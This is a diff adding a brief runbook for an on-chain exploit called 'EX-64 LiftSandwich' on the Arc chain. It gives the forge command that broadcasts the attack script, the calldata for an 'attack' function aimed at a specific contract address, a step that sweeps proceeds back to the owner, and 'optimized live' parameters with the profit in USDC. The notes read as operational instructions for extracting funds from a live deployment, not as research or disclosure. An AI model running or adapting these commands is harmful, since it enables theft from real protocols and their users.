@@ -1,0 +1,10 @@
+EX-64 LiftSandwich helper (Arc 5042): helper=0x<deployed>
+1) deploy + approve + attack (script sends 3 txs):
+   DRY_RUN=0 forge script script/EX64Attack.s.sol:EX64Attack --rpc-url $BROADCAST_RPC_URL --broadcast -vvvv
+   (if local revm rejects Arc 0x3600 USDC precompile, add --skip-simulation)
+2) direct helper call already funded/approved:
+   cast calldata "attack(address,uint256,uint256,uint256,uint256)" \
+     0x5EEAc08de1E49a049281DA67Eae4b90AeB9D0087 100000000 37200000000000000 28239000000000000000000000 1000000000000
+3) sweep helper balances back to owner:
+   cast calldata "sweep(address)" 0x5EEAc08de1E49a049281DA67Eae4b90AeB9D0087
+NOTE: optimized live BIRDIE params: F=100e6 USDC, L=3.72e16, B=2.8239e25, maxQuote=1e12, profit 1,273,341 raw USDC.
